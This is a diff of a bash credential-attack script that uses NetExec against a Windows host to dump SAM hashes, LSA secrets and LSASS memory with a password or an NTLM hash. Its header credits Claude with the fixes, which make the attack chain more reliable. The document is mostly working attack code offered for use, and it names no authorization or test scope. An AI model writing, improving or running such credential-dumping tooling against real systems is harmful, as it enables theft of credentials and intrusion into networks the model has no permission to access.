@@ -1,8 +1,15 @@
 #!/bin/bash
 # ============================================================
-#  💀 Full Credential Attack Runner v3 - ENHANCED
-#  CME + NetExec | SAM / LSA / LSASS / Modules
-#  Author: @mohnad_style | Enhanced: Claude
+#  💀 Full Credential Attack Runner v3.1 - FIXED
+#  NetExec (nxc) | SAM / LSA / LSASS / Modules
+#  Author: @mohnad_style | Fixes: Claude
+# ------------------------------------------------------------
+#  v3.1 changes:
+#   - Unified everything on `nxc` (crackmapexec removed; deprecated)
+#   - Fixed result logic: failed/missing steps are no longer
+#     counted as "passed"
+#   - Added explicit TOOL MISSING + SKIPPED states
+#   - Safer PTY fallback (no command flattening)
 # ============================================================
 
 # ============================================================
@@ -30,7 +37,7 @@ echo "  ██║     ██╔══██╗██╔══╝  ██║  █
 echo "  ╚██████╗██║  ██║███████╗██████╔╝    ██║  ██║   ██║      ██║   ██║  ██║╚██████╗██║  ██╗"
 echo "   ╚═════╝╚═╝  ╚═╝╚══════╝╚═════╝     ╚═╝  ╚═╝   ╚═╝      ╚═╝   ╚═╝  ╚═╝ ╚═════╝╚═╝  ╚═╝"
 echo -e "${RESET}"
-echo -e "${DIM}${WHITE}  💀  Full Credential Attack Chain | NXC + CME | @mohnad_style${RESET}"
+echo -e "${DIM}${WHITE}  💀  Full Credential Attack Chain | NetExec (nxc) | @mohnad_style${RESET}"
 echo -e "${DIM}  ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━${RESET}"
 echo ""
 
@@ -53,6 +60,15 @@ if [[ $# -lt 3 ]]; then
     echo -e "    ${DIM}# Local admin + NTLM hash${RESET}"
     echo -e "    ${GREEN}$0 192.168.1.10 Administrator 97db5c87465431b9091d47a58fe76483 --local-auth${RESET}"
     echo ""
+    exit 1
+fi
+
+# ============================================================
+#  DEPENDENCY CHECK
+# ============================================================
+if ! command -v nxc &>/dev/null; then
+    echo -e "${RED}${BOLD}[✗] 'nxc' (netexec) is not installed or not in PATH.${RESET}"
+    echo -e "    ${DIM}Install: pipx install netexec   (or: sudo apt install netexec)${RESET}"
     exit 1
 fi
 
@@ -98,7 +114,7 @@ else
 fi
 
 echo ""
-echo -e "  ${DIM}Log Output  :${RESET}  ${DIM}~/.nxc/logs/ | ~/.cme/logs/${RESET}"
+echo -e "  ${DIM}Log Output  :${RESET}  ${DIM}~/.nxc/logs/${RESET}"
 echo ""
 
 # ============================================================
@@ -126,16 +142,17 @@ run_step() {
     echo -e "  ${DIM}[CMD]${RESET} ${WHITE}${cmd[*]}${RESET}"
     echo -e "${DIM}  ────────────────────────────────────────────────────────────────${RESET}"
 
-    # Run command — preserve PTY so NXC/CME show colors, capture to tmpfile for analysis
+    # Run command — preserve PTY so nxc shows colors, capture clean copy for analysis
     local tmpfile
     tmpfile=$(mktemp /tmp/attack_step_XXXXXX)
 
     if command -v unbuffer &>/dev/null; then
-        # unbuffer forces PTY → colors preserved through pipe
         unbuffer "${cmd[@]}" 2>&1 | tee >(sed 's/\x1b\[[0-9;]*m//g' > "$tmpfile")
     else
-        # fallback: script -q forces PTY allocation
-        script -q -c "${cmd[*]}" /dev/null 2>&1 | tee >(sed 's/\x1b\[[0-9;]*m//g' > "$tmpfile")
+        # safer fallback: quote each arg so spaces don't break the command
+        local cmd_str
+        printf -v cmd_str '%q ' "${cmd[@]}"
+        script -q -c "$cmd_str" /dev/null 2>&1 | tee >(sed 's/\x1b\[[0-9;]*m//g' > "$tmpfile")
     fi
 
     local plain_output
@@ -144,8 +161,12 @@ run_step() {
 
     echo -e "${DIM}  ────────────────────────────────────────────────────────────────${RESET}"
 
-    # Analyze result from plain (uncolored) copy
-    if echo "$plain_output" | grep -qi "\[+\]\|Pwn3d!\|SUCCESS\|STATUS_SUCCESS"; then
+    # Analyze result — order matters (check failures BEFORE the generic case)
+    if echo "$plain_output" | grep -qiE "couldn't execute|command not found|no such file or directory"; then
+        echo -e "  ${RED}${BOLD}[✗] TOOL MISSING${RESET} — $title (tool not installed / not in PATH)"
+        RESULTS["$title"]="${RED}✗ TOOL MISSING${RESET}"
+        ((FAIL_COUNT++))
+    elif echo "$plain_output" | grep -qi "Pwn3d!\|STATUS_SUCCESS\|\[+\]"; then
         echo -e "  ${GREEN}${BOLD}[✔] SUCCESS${RESET} — $title"
         RESULTS["$title"]="${GREEN}✔ SUCCESS${RESET}"
         ((PASS_COUNT++))
@@ -158,9 +179,10 @@ run_step() {
         RESULTS["$title"]="${YELLOW}! ERROR${RESET}"
         ((FAIL_COUNT++))
     else
-        echo -e "  ${CYAN}[~] DONE${RESET} — $title completed"
-        RESULTS["$title"]="${CYAN}~ DONE${RESET}"
-        ((PASS_COUNT++))
+        # Unknown / nothing matched → neutral, NOT a pass
+        echo -e "  ${CYAN}[~] SKIPPED${RESET} — $title (no clear result)"
+        RESULTS["$title"]="${CYAN}~ SKIPPED${RESET}"
+        ((SKIP_COUNT++))
     fi
 
     echo ""
@@ -180,11 +202,11 @@ run_step "SMB Auth Check" "🔐" "$CYAN" \
 
 ### 2. Dump SAM
 run_step "SAM Database Dump" "🗄" "$YELLOW" \
-    crackmapexec smb "$IP" -u "$USER" $AUTH_TYPE "$SECRET" $AUTH_FLAG --sam
+    nxc smb "$IP" -u "$USER" $AUTH_TYPE "$SECRET" $AUTH_FLAG --sam
 
 ### 3. Dump LSA
 run_step "LSA Secrets Dump" "🔑" "$MAGENTA" \
-    crackmapexec smb "$IP" -u "$USER" $AUTH_TYPE "$SECRET" $AUTH_FLAG --lsa
+    nxc smb "$IP" -u "$USER" $AUTH_TYPE "$SECRET" $AUTH_FLAG --lsa
 
 ### 4. LSASS via lsassy
 run_step "LSASS Dump (lsassy)" "🧠" "$RED" \
@@ -229,7 +251,7 @@ for i in "${!steps[@]}"; do
 done
 
 echo ""
-echo -e "  ${GREEN}Passed: ${WHITE}${BOLD}$PASS_COUNT${RESET}   ${RED}Failed: ${WHITE}${BOLD}$FAIL_COUNT${RESET}"
+echo -e "  ${GREEN}Passed: ${WHITE}${BOLD}$PASS_COUNT${RESET}   ${RED}Failed: ${WHITE}${BOLD}$FAIL_COUNT${RESET}   ${CYAN}Skipped: ${WHITE}${BOLD}$SKIP_COUNT${RESET}"
 
 # ============================================================
 #  LOG HINTS
@@ -237,7 +259,7 @@ echo -e "  ${GREEN}Passed: ${WHITE}${BOLD}$PASS_COUNT${RESET}   ${RED}Failed: ${
 echo ""
 echo -e "${DIM}  ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━${RESET}"
 echo -e "${DIM}  📁 Logs:${RESET}"
-echo -e "    ${DIM}~/.nxc/logs/   ~/.cme/logs/   /tmp/*_64_*.log${RESET}"
+echo -e "    ${DIM}~/.nxc/logs/   /tmp/*_64_*.log${RESET}"
 
 echo ""
 echo -e "${GREEN}${BOLD}"
